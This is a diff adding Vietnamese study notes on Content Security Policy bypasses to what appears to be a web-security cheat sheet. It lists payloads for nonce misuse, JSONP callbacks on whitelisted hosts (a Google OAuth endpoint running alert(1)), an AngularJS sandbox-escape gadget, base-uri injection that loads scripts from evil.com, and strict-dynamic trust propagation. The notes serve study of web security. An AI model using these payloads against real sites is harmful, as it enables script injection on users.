@@ -471,3 +471,62 @@ Nó vẫn là JavaScript hợp lệ và được JavaScript Engine xử lý bìn
 
 Sử dụng công cụ `https://jsfuck.com/` để hỗ trợ chuyển code js sang dạng JSFuck<br>
 https://js.retn0.kr/ (tạo chuỗi jsfuck ngắn hơn)
+
+## ByPass CSP
+https://freedium-mirror.cfd/https://medium.com/@marduk.i.am/breaking-csps-65e760cd5769#bypass-1-nonce-misuse
+
+### lý thuyết
+#### Bypass 1: Nonce Misuse
+sử dụng 1 nonce trong mỗi lần reload trang <br>
+Nếu có thể controlll được thẻ có nonce sẵn thì cứ thế mà dùng
+
+#### Bypass 2: JSONP endpoints on whitelisted hosts
+Tìm kiếm JSONP endpoints  của domain trong whitelist .JSONP endpoint (JSON with Padding endpoint) là một endpoint trả về dữ liệu JSON được bao bọc bên trong một lời gọi hàm JavaScript, thay vì trả về JSON thuần túy.<br>
+Ví dụ:<br>
+`<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1)//">` thì response trả về là `alert(1)({"error": "invalid_token"})`đây là Hợp lệ về cú pháp (syntax),JavaScript Engine hiểu đây là hai lời gọi hàm liên tiếp:
+```javascript
+// Bước 1: Thực thi alert(1)
+let result = alert(1);
+
+// Bước 2: Gọi giá trị trả về như một hàm
+result({"error": "invalid_token"});
+```
+
+##### Bypass 3: Trusted third-party JavaScript gadget abuse
+ý tưởng là load một thư viện từ whitelisted host ví dụ như load 1 version cũ của  AngularJS rồi dùng expression sandbox bypass:
+```javascript
+<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.0/angular.min.js"></script>
+<div ng-app ng-csp>
+  {{constructor.constructor('alert(1)')()}}
+</div>
+```
+##### Bypass 4: `base-uri` Injection
+Một trang web sử dụng  `relative path` ví dụ `<script src="/app.js"></script>` thì thực tế nó sẽ gọi `https://target.com/app.js`
+nếu có thê chèn `<base href="https://evil.com/">` thì `base_url` sẽ là` https://evil.com/` nên đường dẫn sẽ gọi là `https://evil.com/app.js`.
+
+##### Bypass 5: Strict-dynamic and its Narrow Exception
+`strict-dynamic`là một directive value trong CSP cho phép lan truyền sự tin cậy (Trust Propagation) từ script đã được xác thực bằng nonce hoặc hash sang các script được tải động.
+Ví dụ:<br>
+```javascript
+// Content-Security-Policy: script-src 'nonce-abc123' 'strict-dynamic'
+<script nonce="abc123">
+    const script = document.createElement("script");
+    script.src = "https://cdn.example.com/library.js";
+    document.head.appendChild(script);
+</script>
+
+```
+Trình duyệt sẽ cho phép tải và thực thi library.js mặc dù:
+- library.js không có nonce.
+- cdn.example.com không nằm trong whitelist.
+- cdn.example.com không cùng origin với website.
+
+Lưu ý: 
+- `Content-Security-Policy: script-src 'self' 'nonce-abc123' https://cdn.com 'strict-dynamic'` nó sẽ tương đương với `Content-Security-Policy: script-src 'nonce-abc123' 'strict-dynamic'`Vì `'strict-dynamic'` được thiết kế để loại bỏ cơ chế tin cậy dựa trên danh sách domain (whitelist) và thay thế bằng cơ chế tin cậy dựa trên nonce/hash.
+- Theo cơ chế `strict-dynamic`, script con được tạo bởi script đáng tin cậy sẽ được tin tưởng và thực thi, bất kể nó không có nonce.
+
+##### Cạm bẫy phổ biến: Khi 'unsafe-inline' không có nghĩa như bạn nghĩ
+`Content-Security-Policy: script-src 'nonce-abc123' 'unsafe-inline'`<br>
+Bạn có thể nhìn vào CSP này và nghĩ: "À! 'unsafe-inline' xuất hiện, nên tôi có thể chèn <script>alert(1)</script> và nó sẽ chạy."<br>
+Trong trình duyệt hiện đại, bạn sẽ sai, 'nonce-abc123' sẽ được ưu tiên hơn 'unsafe-inline'. Điều này tồn tại đặc biệt để các trình duyệt cũ, không có hỗ trợ nonce, sẽ quay lại 'unsafe-inline' (suy giảm nhẹ nhàng) trong khi các trình duyệt hiện đại lại thực thi nghiêm ngặt nonce.
+
